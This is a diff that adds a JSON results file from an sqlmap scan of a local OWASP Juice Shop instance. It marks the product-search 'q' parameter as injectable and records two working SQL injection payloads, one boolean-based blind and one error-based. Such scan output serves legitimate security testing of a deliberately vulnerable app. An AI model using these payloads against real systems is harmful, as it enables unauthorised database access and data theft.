@@ -1,0 +1,32 @@
+{
+  "tool": "sqlmap_check",
+  "url": "http://localhost:3000",
+  "status": "completed",
+  "vulnerable": true,
+  "app_profile": "juiceshop",
+  "risk_level": "critical",
+  "endpoints_tested": 2,
+  "test_results": [
+    {
+      "url": "http://localhost:3000/rest/products/search",
+      "param": "q",
+      "status": "completed",
+      "vulnerable": true,
+      "verdict_line": "sqlmap identified the following injection point(s) with a total of 152 HTTP(s) requests:",
+      "payloads": [
+        "Type: boolean-based blind",
+        "Payload: q=a%' AND 2501=2501 AND 'NXRx%'='NXRx",
+        "Type: error-based",
+        "Payload: q=a%' AND 2165=JSON_EXTRACT(CHAR(123,125),CHAR(113,107,120,120,113)||(SELECT (CASE WHEN (2165=2165) THEN 1 ELSE 0 END))||CHAR(113,122,122,112,113)) AND 'fIdk%'='fIdk"
+      ]
+    },
+    {
+      "url": "http://localhost:3000/rest/track-order",
+      "param": "id",
+      "status": "completed",
+      "vulnerable": false,
+      "note": "endpoint answers HTTP 500: not found or not reachable, so the claim cannot be reproduced"
+    }
+  ],
+  "note": "POST endpoints (e.g. login) are not tested by this tool yet"
+}
